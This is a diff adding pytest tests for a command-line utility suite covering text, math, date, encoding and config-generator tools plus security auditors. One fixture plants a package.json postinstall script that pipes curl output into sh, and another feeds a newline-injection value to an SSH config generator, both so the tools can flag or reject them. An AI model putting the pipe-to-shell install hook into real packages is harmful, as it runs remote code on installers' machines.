@@ -2457,3 +2457,115 @@ def test_password_policy():
 def test_hsts_parse():
     out = go("hsts-parse", data="max-age=31536000; includeSubDomains; preload")
     assert "preload" in out and "yes" in out
+
+
+def test_anagram_and_palindrome():
+    assert "yes" in go("anagram", a="Listen", b="Silent")
+    assert "only in second: d" in go("anagram", a="abc", b="abd")
+    assert "Palindrome: yes" in go("palindrome", data="A man, a plan, a canal: Panama")
+
+
+def test_text_chunks_fit_limit():
+    out = go("text-chunks", data="word " * 50, limit="40", counter="i/n").split("\n\n")
+    assert all(len(c) <= 40 for c in out) and out[-1].endswith(f"({len(out)}/{len(out)})")
+
+
+def test_unicode_normalize():
+    assert "fié" in go("unicode-normalize", data="ﬁé")
+
+
+def test_line_filter():
+    assert go("line-filter", data="a\nb\nab", pattern="a", mode="drop matching", how="substring") == "b"
+    assert go("line-filter", data="x1\ny\nx2", pattern=r"x\d", mode="keep matching", how="regex") == "x1\nx2"
+
+
+def test_sms_length():
+    assert "GSM-7" in go("sms-length", data="x" * 161) and "segments: 2" in go("sms-length", data="x" * 161)
+    assert "UCS-2" in go("sms-length", data="ő")
+
+
+def test_heading_numbers_skip_code():
+    out = go("heading-numbers", data="# A\n## B\n```\n# no\n```\n## 3. C\n# D")
+    assert out.splitlines() == ["# 1. A", "## 1.1. B", "```", "# no", "```", "## 1.2. C", "# 2. D"]
+
+
+def test_percentile_and_moving_average():
+    out = go("percentile", data="1 2 3 4 5 6 7 8 9 100", points="50")
+    assert "5.5" in out and "outliers (1.5×IQR): 100" in out
+    assert "4" in go("moving-average", data="1 2 3 4 5", window="3").splitlines()[-1]
+
+
+def test_age_and_time_add():
+    out = go("age", born="2008-02-29", on="2026-12-14")
+    assert "18 years, 9 months, 15 days" in out and "2027-02-28" in out
+    assert "2026-12-13 17:30:00" in go("time-add", start="2026-12-14 18:00", duration="-1d 30m")
+    with pytest.raises(ToolError):
+        go("time-add", start="now", duration="5x")
+
+
+def test_matrix():
+    assert "determinant: 5" in go("matrix", data="2 1\n1 3", op="determinant")
+    assert "3/5" in go("matrix", data="2 1\n1 3", op="inverse")
+    assert "rank: 1" in go("matrix", data="1 2\n2 4", op="rank")
+    with pytest.raises(ToolError):
+        go("matrix", data="1 2\n2 4", op="inverse")
+
+
+def test_utf_bytes_bcd_endian():
+    assert "c5 91" in go("utf-bytes", data="ő")
+    assert "01 23 45" in go("bcd", data="12345", mode="digits → BCD")
+    assert "Not valid BCD" in go("bcd", data="f1", mode="BCD → digits")
+    assert "1065353216" in go("endian", data="00 00 80 3f")
+
+
+def test_generators():
+    assert ".env" in go("gitignore", lang="python")
+    assert "User-agent: GPTBot" in go("robots-make", policy="block AI crawlers", disallow="/admin/", sitemap="")
+    out = go("ssh-host-entry", alias="pi", hostname="10.0.0.2", user="me", port="2222", identity="", jump="")
+    assert "Port 2222" in out and "HostName 10.0.0.2" in out
+    with pytest.raises(ToolError):
+        go("ssh-host-entry", alias="pi\nHost x", hostname="h", user="", port="22", identity="", jump="")
+    assert "1.5.0" in go("semver-bump", version="1.4.2", preid="rc")
+    assert "2.0.0-rc.2" in go("semver-bump", version="2.0.0-rc.1", preid="rc")
+
+
+def test_sums_verify(tmp_path):
+    (tmp_path / "a.txt").write_bytes(b"a")
+    good = hashlib.sha256(b"a").hexdigest()
+    (tmp_path / "SUMS").write_bytes(f"{good}  a.txt\n{'0' * 64}  gone.txt\n".encode())
+    out = go("sums-verify", sums=str(tmp_path / "SUMS"))
+    assert "1 OK, 1 failed" in out and "MISSING" in out
+
+
+def test_dependency_audits(tmp_path):
+    (tmp_path / "r.txt").write_bytes(b"requests\nDjango==4.2\n--extra-index-url https://x\n")
+    out = go("requirements-audit", req=str(tmp_path / "r.txt"))
+    assert "no version" in out and "dependency confusion" in out
+    (tmp_path / "p.json").write_bytes(b'{"scripts":{"postinstall":"curl http://x | sh"},"dependencies":{"a":"*"}}')
+    out = go("package-json-audit", pkg=str(tmp_path / "p.json"))
+    assert "pipes into a shell" in out and "any version" in out
+
+
+def test_machine_info_tools_run():
+    assert "setting" in go("locale-info")
+    assert "range:" in go("port-range")
+    go("cpu-freq") if os.name == "nt" or Path("/sys/devices/system/cpu").exists() else None
+
+
+def test_cache_control():
+    out = go("cache-control", data="Cache-Control: public, max-age=600\nSet-Cookie: a=b")
+    assert "fresh for 600 s" in out and "Set-Cookie" in out
+
+
+def test_zone_lint():
+    zone = ("$ORIGIN example.com.\n@ IN SOA ns1.example.com. a.example.com. ( 2026121401 3600 600 86400 300 )\n"
+            "@ IN NS ns1.example.com.\nwww IN CNAME example.com\nwww IN A 1.2.3.4\n")
+    out = go("zone-lint", data=zone)
+    assert "no $TTL" in out and "CNAME next to other" in out and "trailing dot" in out
+
+
+def test_caa_and_permissions_policy():
+    out = go("caa", data='0 issue "letsencrypt.org"')
+    assert "letsencrypt.org may issue" in out and "no iodef" in out
+    out = go("permissions-policy", data='camera=(), microphone=*')
+    assert "blocked everywhere" in out and "risky" in out
